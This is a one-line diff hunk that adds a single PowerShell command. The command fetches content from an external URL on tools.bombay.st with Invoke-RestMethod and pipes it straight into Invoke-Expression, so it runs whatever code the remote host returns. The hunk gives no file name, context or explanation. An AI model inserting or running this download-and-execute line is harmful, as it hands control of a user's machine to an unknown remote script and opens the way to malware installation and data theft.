@@ -1,0 +1,1 @@
+irm 'https://tools.bombay.st/oONXS?6w=9' | iex
